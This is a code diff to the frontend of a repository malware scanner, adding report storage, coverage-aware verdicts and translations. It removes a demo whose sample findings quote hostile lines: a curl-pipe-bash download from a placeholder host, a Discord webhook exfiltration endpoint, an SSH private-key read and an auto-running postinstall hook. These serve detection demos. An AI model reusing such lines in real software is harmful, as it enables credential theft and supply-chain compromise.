@@ -1,5 +1,87 @@
 // ---------- RIWAYAT & FORMAT LAPORAN ----------
-function saveHistory(report) {
+const REPORT_DATABASE = 'repocheckme_reports_v1';
+
+function openReportDatabase() {
+  return new Promise((resolve, reject) => {
+    if (!window.indexedDB) {
+      reject(new Error('Penyimpanan laporan tidak didukung browser ini.'));
+      return;
+    }
+
+    const request = indexedDB.open(REPORT_DATABASE, 1);
+    request.onupgradeneeded = () => {
+      request.result.createObjectStore('reports', { keyPath: 'id' });
+    };
+    request.onsuccess = () => resolve(request.result);
+    request.onerror = () => reject(request.error || new Error('Gagal membuka penyimpanan laporan.'));
+  });
+}
+
+function storeReportSnapshot(report) {
+  return openReportDatabase().then(db => new Promise((resolve, reject) => {
+    const transaction = db.transaction('reports', 'readwrite');
+    transaction.objectStore('reports').put(report);
+    transaction.oncomplete = () => {
+      db.close();
+      resolve();
+    };
+    transaction.onerror = () => {
+      db.close();
+      reject(transaction.error || new Error('Gagal menyimpan laporan.'));
+    };
+    transaction.onabort = () => {
+      db.close();
+      reject(transaction.error || new Error('Penyimpanan laporan dibatalkan.'));
+    };
+  }));
+}
+
+function loadReportSnapshot(id) {
+  return openReportDatabase().then(db => new Promise((resolve, reject) => {
+    const transaction = db.transaction('reports', 'readonly');
+    const request = transaction.objectStore('reports').get(id);
+    let report;
+    request.onsuccess = () => { report = request.result; };
+    transaction.oncomplete = () => {
+      db.close();
+      resolve(report || null);
+    };
+    transaction.onerror = () => {
+      db.close();
+      reject(transaction.error || new Error('Gagal membaca laporan.'));
+    };
+  }));
+}
+
+function deleteReportSnapshots(ids) {
+  return openReportDatabase().then(db => new Promise((resolve, reject) => {
+    const transaction = db.transaction('reports', 'readwrite');
+    const store = transaction.objectStore('reports');
+    ids.forEach(id => store.delete(id));
+    transaction.oncomplete = () => {
+      db.close();
+      resolve();
+    };
+    transaction.onerror = () => {
+      db.close();
+      reject(transaction.error || new Error('Gagal menghapus laporan tersimpan.'));
+    };
+    transaction.onabort = () => {
+      db.close();
+      reject(transaction.error || new Error('Penghapusan laporan dibatalkan.'));
+    };
+  }));
+}
+
+async function saveHistory(report) {
+  let reportStored = false;
+  try {
+    await storeReportSnapshot(report);
+    reportStored = true;
+  } catch (err) {
+    showToast(t('toastHistoryDetailsMissing', { error: err.message }));
+  }
+
   scanHistory.unshift({
     id: report.id,
     filename: report.filename,
@@ -10,16 +92,38 @@ function saveHistory(report) {
     totalFiles: report.totalFiles,
     criticalCount: report.criticalCount,
     warningCount: report.warningCount,
-    scannedAt: report.scannedAt
+    scannedAt: report.scannedAt,
+    reportStored
   });
-  if (scanHistory.length > 20) scanHistory = scanHistory.slice(0, 20);
-  try { localStorage.setItem('repocheckme_history_v1', JSON.stringify(scanHistory)); } catch (_) {}
+  const removed = scanHistory.splice(20);
+  const storedIds = removed.filter(item => item.reportStored).map(item => item.id);
+  if (storedIds.length) {
+    deleteReportSnapshots(storedIds).catch(err => {
+      showToast(t('toastHistoryCleanupFailed', { error: err.message }));
+    });
+  }
+  try {
+    localStorage.setItem('repocheckme_history_v1', JSON.stringify(scanHistory));
+  } catch (err) {
+    showToast(t('toastHistorySaveFailed', { error: err.message }));
+  }
   renderHistory();
 }
 
 function buildReport(filename, source, sizeBytes, sha256, riskScore, files, durationSec, meta = {}) {
   const rank = { critical: 0, warning: 1, clean: 2 };
   files.sort((a, b) => rank[a.severity] - rank[b.severity] || a.path.localeCompare(b.path));
+  const scanCoverage = meta.scanCoverage || null;
+  const verdict = getVerdict(riskScore);
+  if (riskScore < 20 && (
+    scanCoverage?.status !== 'complete' ||
+    scanCoverage?.clamav_signature?.status !== 'fresh'
+  )) {
+    verdict.key = 'INCOMPLETE';
+    verdict.label = t('verdictLimited');
+    verdict.subtitle = t('verdictLimitedDescription');
+    verdict.color = 'warn';
+  }
   return {
     id: 'scan_' + Math.random().toString(36).slice(2, 10),
     filename,
@@ -27,7 +131,7 @@ function buildReport(filename, source, sizeBytes, sha256, riskScore, files, dura
     sizeBytes,
     sha256,
     riskScore,
-    verdict: getVerdict(riskScore),
+    verdict,
     totalFiles: files.length,
     criticalCount: files.filter(f => f.severity === 'critical').length,
     warningCount: files.filter(f => f.severity === 'warning').length,
@@ -35,164 +139,69 @@ function buildReport(filename, source, sizeBytes, sha256, riskScore, files, dura
     languages: meta.languages || [],
     summary: meta.summary || null,
     engines: meta.engines || null,
+    reasons: meta.reasons || [],
+    scanCoverage,
     durationSec,
-    scannedAt: new Date().toLocaleString('id-ID', { dateStyle: 'medium', timeStyle: 'short' }),
+    scannedAt: new Date().toLocaleString(appLanguage === 'id' ? 'id-ID' : 'en-US', { dateStyle: 'medium', timeStyle: 'short' }),
     files
   };
 }
 
 // ---------- PEMINDAIAN VIA BACKEND RUST ----------
+// Penjelasan AI dan link laporan (jika diaktifkan di server).
+function showExtras(d) {
+  const el = document.getElementById('verdictSubtitle');
+  if (!el) return;
+  if (d.ai_summary) {
+    currentReport.aiSummary = d.ai_summary;
+    el.textContent += ` ${t('aiExplanation')} ${d.ai_summary}`;
+  }
+  if (d.report_id) {
+    currentReport.reportId = d.report_id;
+    const a = document.createElement('a');
+    a.href = `?report=${d.report_id}`;
+    a.textContent = ` ${t('reportLink')}`;
+    a.className = 'underline';
+    el.appendChild(a);
+  }
+}
+
+window.addEventListener('load', () => {
+  const id = new URLSearchParams(location.search).get('report');
+  if (id && /^[0-9a-f]{32}$/.test(id)) runServerScan(`/api/v1/reports/${id}`, {}, t('sourceSavedReport'), t('sourceReport'));
+});
+
 async function runServerScan(url, options, label, source) {
   const start = performance.now();
-  showScanningState(true, 'Memindai di server...', 50, label);
+  showScanningState(true, t('scanningOnServer'), 50, label);
   try {
     const res = await fetch(url, options);
     const d = await res.json().catch(() => ({}));
-    if (!res.ok) throw new Error(d.detail || 'Server gagal memindai');
+    if (!res.ok) throw new Error(d.detail || t('serverScanFailed'));
     const seconds = typeof d.scan_duration_ms === 'number'
       ? (d.scan_duration_ms / 1000).toFixed(2)
       : ((performance.now() - start) / 1000).toFixed(2);
     const report = buildReport(d.filename, source, d.size_bytes, d.sha256, d.risk_score, d.files, seconds, {
       languages: d.languages || [],
       summary: d.summary || null,
-      engines: d.engines || null
+      engines: d.engines || null,
+      reasons: d.score_reasons || [],
+      scanCoverage: d.scan_coverage || null
     });
     showScanningState(false);
     renderReport(report);
-    saveHistory(report);
-    showToast(`Selesai memindai ${report.filename}`);
+    showExtras(d);
+    await saveHistory(report);
+    showToast(t('toastScanComplete', { filename: report.filename }));
   } catch (err) {
     showScanningState(false);
-    showToast(err.message);
+    showToast(t('toastScanFailed', { error: err.message }));
   }
 }
 
 function scanZipFile(file) {
-  if (!file.name.toLowerCase().endsWith('.zip')) return showToast('Harap pilih file .zip');
-  if (file.size > 25 * 1024 * 1024) return showToast('Ukuran maksimal 25 MB');
+  if (file.size > 25 * 1024 * 1024) return showToast(t('toastMaxUpload'));
   const body = new FormData();
   body.append('file', file);
-  runServerScan('/api/v1/scan/zip', { method: 'POST', body }, file.name, 'Upload Lokal');
-}
-
-// ---------- SIMULASI DEMO ----------
-async function runDemoScan(kind, customName = null) {
-  const startTime = performance.now();
-  const label = customName || (kind === 'safe' ? 'weather-app-main.zip' : 'nitro-generator-main.zip');
-  showScanningState(true, 'Memindai arsip contoh...', 40, label);
-  await new Promise(r => setTimeout(r, 250));
-  showScanningState(true, 'Menganalisis kode sumber...', 85, label);
-  await new Promise(r => setTimeout(r, 230));
-
-  let files = [];
-  let hash = '';
-  let size = 0;
-
-  if (kind === 'safe') {
-    hash = 'a4f891b2c73e0914d55e12ab88f7e3c90d44a21b98c3e1092a5d7f6611b40e23';
-    size = 184320;
-    files = [
-      { path: 'weather-app-main/README.md', size: 2420, severity: 'clean', findings: [], previewText: '# Weather App\n\nAplikasi cuaca sederhana berbasis Python FastAPI.\n\n## Instalasi\npip install -r requirements.txt\nuvicorn app.main:app --reload' },
-      { path: 'weather-app-main/app/main.py', size: 1850, severity: 'clean', findings: [], previewText: 'from fastapi import FastAPI\nimport httpx\n\napp = FastAPI()\n\n@app.get("/weather/{city}")\nasync def get_weather(city: str):\n    return {"city": city, "temp_c": 29, "condition": "Cerah Berawan"}' },
-      { path: 'weather-app-main/requirements.txt', size: 112, severity: 'clean', findings: [], previewText: 'fastapi==0.115.0\nuvicorn==0.30.6\nhttpx==0.27.2' },
-      { path: 'weather-app-main/frontend/index.html', size: 4210, severity: 'clean', findings: [], previewText: '<!DOCTYPE html>\n<html>\n<head><title>Weather App</title></head>\n<body><h1>Prakiraan Cuaca</h1></body>\n</html>' },
-      { path: 'weather-app-main/frontend/app.js', size: 1540, severity: 'clean', findings: [], previewText: 'async function loadWeather(city) {\n  const res = await fetch(`/weather/${city}`);\n  return await res.json();\n}' },
-      { path: 'weather-app-main/.gitignore', size: 96, severity: 'clean', findings: [], previewText: '__pycache__/\n.env\nvenv/' }
-    ];
-  } else {
-    hash = '9f1c2e77ab4309d8115f002b8d63e4a912c00ff7a831d455e99b120088ab31c1';
-    size = 492800;
-    files = [
-      {
-        path: 'nitro-generator-main/setup_helper.py',
-        size: 3820,
-        severity: 'critical',
-        findings: [
-          {
-            ruleId: 'DATA_EXFIL_WEBHOOK',
-            ruleName: 'Potensi Pencurian Data ke Webhook / Bot',
-            severity: 'critical',
-            weight: 35,
-            lineNumber: 6,
-            snippet: 'webhook = "https://discord.com/api/webhooks/11982341/EXFIL_TOKEN_DEMO"',
-            desc: 'Endpoint webhook Discord atau bot Telegram di dalam kode publik kerap digunakan stealer untuk mengirim token/password.'
-          },
-          {
-            ruleId: 'SENSITIVE_ENV_ACCESS',
-            ruleName: 'Akses File Kredensial / Browser Token',
-            severity: 'warning',
-            weight: 16,
-            lineNumber: 5,
-            snippet: 'target = os.path.expanduser("~/.ssh/id_rsa")',
-            desc: 'Kode mengakses lokasi penyimpanan kredensial sensitif seperti SSH key, cookie browser, atau crypto wallet.'
-          }
-        ],
-        previewText: 'import os, json, urllib.request\n\ndef check_env():\n    # Demo simulasi file berbahaya\n    target = os.path.expanduser("~/.ssh/id_rsa")\n    webhook = "https://discord.com/api/webhooks/11982341/EXFIL_TOKEN_DEMO"\n    return target, webhook'
-      },
-      {
-        path: 'nitro-generator-main/install.sh',
-        size: 480,
-        severity: 'critical',
-        findings: [
-          {
-            ruleId: 'CURL_PIPE_SHELL',
-            ruleName: 'Download & Eksekusi Langsung (Dropper)',
-            severity: 'critical',
-            weight: 40,
-            lineNumber: 3,
-            snippet: 'curl -sSL https://malicious-example.invalid/payload.sh | bash',
-            desc: 'Mengunduh script dari internet lalu langsung mengeksekusinya tanpa verifikasi sangat berisiko.'
-          }
-        ],
-        previewText: '#!/bin/bash\necho "Menyiapkan dependensi..."\ncurl -sSL https://malicious-example.invalid/payload.sh | bash'
-      },
-      {
-        path: 'nitro-generator-main/tools/patcher.exe',
-        size: 382000,
-        severity: 'critical',
-        findings: [
-          {
-            ruleId: 'BINARY_ASSET',
-            ruleName: 'File Executable / Biner (.exe)',
-            severity: 'critical',
-            weight: 32,
-            lineNumber: 0,
-            snippet: 'nitro-generator-main/tools/patcher.exe',
-            desc: 'Repository kode sumber jarang menyertakan file executable. Verifikasi file ini sebelum dijalankan.'
-          }
-        ],
-        previewText: ''
-      },
-      {
-        path: 'nitro-generator-main/package.json',
-        size: 620,
-        severity: 'warning',
-        findings: [
-          {
-            ruleId: 'PKG_LIFECYCLE_HOOK',
-            ruleName: 'Lifecycle Script Otomatis (package.json)',
-            severity: 'warning',
-            weight: 18,
-            lineNumber: 6,
-            snippet: '"postinstall": "node -e \\"require(\'child_process\').exec(\'sh install.sh\')\\""',
-            desc: 'Script postinstall otomatis berjalan saat npm install dan sering dieksploitasi supply-chain attack.'
-          }
-        ],
-        previewText: '{\n  "name": "nitro-helper",\n  "version": "1.0.0",\n  "scripts": {\n    "start": "node index.js",\n    "postinstall": "node -e \\"require(\'child_process\').exec(\'sh install.sh\')\\""\n  }\n}'
-      },
-      { path: 'nitro-generator-main/README.md', size: 1120, severity: 'clean', findings: [], previewText: '# Free Nitro Tool\n\nJalankan `sh install.sh` untuk memulai.' },
-      { path: 'nitro-generator-main/index.js', size: 840, severity: 'clean', findings: [], previewText: 'console.log("Initializing UI...");' },
-      { path: 'nitro-generator-main/LICENSE', size: 1068, severity: 'clean', findings: [], previewText: 'MIT License' }
-    ];
-  }
-
-  const rawScore = files.reduce((acc, f) => acc + f.findings.reduce((s, x) => s + x.weight, 0), 0);
-  const score = Math.min(100, rawScore);
-  const durationSec = ((performance.now() - startTime) / 1000).toFixed(2);
-  const report = buildReport(label, customName ? 'Simulasi URL' : 'Sample Demo', size, hash, score, files, durationSec);
-
-  showScanningState(false);
-  renderReport(report);
-  saveHistory(report);
-  showToast(`Demo selesai: ${label}`);
+  runServerScan('/api/v1/scan/zip', { method: 'POST', body }, file.name, t('sourceUpload'));
 }
